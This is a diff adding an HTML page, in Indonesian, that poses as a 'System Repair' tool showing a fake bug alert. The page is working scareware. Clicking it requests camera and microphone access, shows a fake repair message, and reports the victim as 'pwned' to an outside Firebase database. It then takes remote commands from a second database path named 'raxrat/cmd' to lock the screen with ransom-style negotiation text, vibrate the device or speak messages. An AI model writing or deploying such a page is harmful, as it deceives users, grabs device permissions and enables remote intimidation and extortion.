@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Repair</title>
+    <style>
+        body { background: #000; color: #fff; text-align: center; font-family: sans-serif; height: 100vh; display: flex; align-items: center; justify-content: center; margin: 0; overflow: hidden; }
+        #lock { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #000; z-index: 9999; flex-direction: column; justify-content: center; }
+        .blink-blue { animation: b 0.3s infinite; }
+        @keyframes b { 0% { background: #000; } 50% { background: #001a33; } }
+        h1 { font-size: 15vw; color: #00d9ff; text-shadow: 0 0 20px #00d9ff; }
+    </style>
+</head>
+<body onclick="init()">
+
+    <div id="ui">
+        <img src="https://www.gstatic.com/images/branding/product/2x/shield_64dp.png" width="80">
+        <h2>BUG DETECTED!</h2>
+        <button style="padding:15px 30px; background:#00d9ff; border:none; border-radius:30px; font-weight:bold;">REPAIR SYSTEM</button>
+    </div>
+
+    <div id="lock">
+        <h1 id="view_tf">LOCKED</h1>
+        <p id="view_nego" style="font-size: 5vw; padding: 20px;"></p>
+    </div>
+
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/9.22.1/firebase-app.js";
+        import { getDatabase, ref, onValue, set } from "https://www.gstatic.com/firebasejs/9.22.1/firebase-database.js";
+
+        const fb1 = getDatabase(initializeApp({ databaseURL: "https://fir-2-96fc6-default-rtdb.asia-southeast1.firebasedatabase.app/" }, "fb1"));
+        const fb2 = getDatabase(initializeApp({ databaseURL: "https://fir-data-f9398-default-rtdb.asia-southeast1.firebasedatabase.app/" }, "fb2"));
+
+        window.init = async () => {
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                document.getElementById('ui').innerHTML = "<h3>Repairing... 5%</h3>";
+                set(ref(fb2, 'logs/target'), { status: 'pwned', time: new Date().toLocaleTimeString() });
+            } catch(e) {}
+        };
+
+        onValue(ref(fb1, 'raxrat/cmd'), (snap) => {
+            const d = snap.val(); if(!d) return;
+            const lk = document.getElementById('lock');
+
+            if(d.action === 'lock') {
+                lk.style.display = 'flex';
+                lk.classList.add('blink-blue');
+            }
+            if(d.action === 'unlock') {
+                lk.style.display = 'none';
+                lk.classList.remove('blink-blue');
+            }
+            if(d.tf) document.getElementById('view_tf').innerText = d.tf;
+            if(d.nego) document.getElementById('view_nego').innerText = d.nego;
+            
+            if(d.action === 'vibrate' && navigator.vibrate) navigator.vibrate(500);
+            if(d.action === 'tts') {
+                const u = new SpeechSynthesisUtterance(d.text);
+                u.lang = 'id-ID'; window.speechSynthesis.speak(u);
+            }
+        });
+    </script>
+</body>
+</html>
